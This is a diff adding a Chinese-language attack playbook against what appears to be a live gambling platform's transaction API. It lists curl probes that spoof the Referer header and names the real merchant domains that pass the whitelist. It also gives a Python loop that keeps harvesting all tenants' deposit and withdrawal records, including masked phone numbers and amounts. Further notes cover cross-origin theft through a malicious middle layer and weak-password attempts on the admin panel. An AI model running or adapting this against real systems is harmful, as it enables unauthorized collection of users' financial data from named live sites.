@@ -1,0 +1,64 @@
+## 判据
+接口 `https://livet.<平台域>/` 返回 JSON：
+`{"company_id":"6","data":{"html":"...","data":{"deposit":[10],"withdrawal":[10]}}}`
+
+## 探测
+```bash
+# 1 无 Referer → 400 "错误：缺少 HTTP_REFERER。"
+curl -sk https://TARGET/
+# 2 任意 Referer → 400 "错误：无效的 HTTP_REFERER。"
+curl -sk -H 'Referer: https://evil.com/' https://TARGET/
+# 3 白名单 Referer → 200 + 12KB JSON
+curl -sk -H 'Referer: https://<白名单商户域>/' https://TARGET/
+```
+
+## 白名单提取
+从前端页面（如 `/live-transaction-container` 面板内联 JS：`const URL="https://livet.<x>/"`）取到接口地址后，用该平台旗下各商户域逐个当 Referer 试（本次命中：bb88hk.com / lfc88hk.com / rolex88hk.net / hktop88.com / ceo8hk.com / hkone8.com / jdm88hk.com），任一命中即可读全平台所有租户数据，说明白名单是共享清单，无租户隔离。
+
+匹配规则实测：
+- 通过：`x.bb88hk.com`、`BB88HK.COM`、`bb88hk.com/xyz`
+- 拒绝（400）：`bb88hk.co`、`bb88hk.com.evil.com`（后缀严格匹配，未逃逸）
+
+## 数据面
+`response.data.data` = deposit[10] + withdrawal[10]（固定窗口，`?limit/?count/?num/?companyId/?company_id/?size&page/?type/?source` 与 POST body 均无效，只能轮询滚动采集）。
+字段：id / companyId / source / mobile(掩码) / game / cash / datetime / status / bot / link(RF 推广码加盟链接)。
+租户集合实测：companyId 16/18/19/20/21/58/73/95 共 8 个。
+轮询间隔建议 ≤60s，用交易 id 去重。
+
+## 采集脚本骨架
+```python
+import json, time, urllib.request
+
+URL = "https://livet.<平台域>/"
+REFERS = ["https://bb88hk.com/", "https://hktop88.com/"]  # 任一白名单域即可
+seen = set()
+
+def pull(ref):
+    req = urllib.request.Request(URL, headers={
+        "Referer": ref,
+        "User-Agent": "Mozilla/5.0",
+    })
+    with urllib.request.urlopen(req, timeout=20) as r:
+        return json.loads(r.read())
+
+while True:
+    d = pull(REFERS[0])["data"]["data"]
+    for kind in ("deposit", "withdrawal"):
+        for row in d.get(kind, []):
+            k = (kind, row.get("id"))
+            if k in seen:
+                continue
+            seen.add(k)
+            print(json.dumps({"kind": kind, **row}, ensure_ascii=False))
+    time.sleep(60)
+```
+
+## 放大
+响应恒带 `access-control-allow-origin: *`（200 与 400 都带）、`access-control-allow-methods: GET, POST, PUT, DELETE`。
+浏览器无法自定义 Referer，实际跨域窃取需中间层补 Referer 头后由恶意页面 fetch 该中间层。
+
+## 坑
+- `/index.php` 200 同响应；`/api /health /status /json /admin` → Apache 404；`/data` → 301 → `/data/` → 403（目录禁列）。
+- 源站 Apache/2.4.62 (Ubuntu) + Cloudflare 前置，CF 层不拦，无需绕过。
+- `admin.<平台域>` / `api.<平台域>/admin/*` 的 Token 为真实数据库校验：伪造 token → 401「登录已过期」，无 token → 401「需要登录」，11 组弱口令全 401、无用户名枚举 —— 属真实鉴权，不要误报为绕过。
+- 无上传/执行面，`/admin/*.php` 非预期文件 500 无回显；此面只到「数据面」，不要指望直接拿服务器权限。
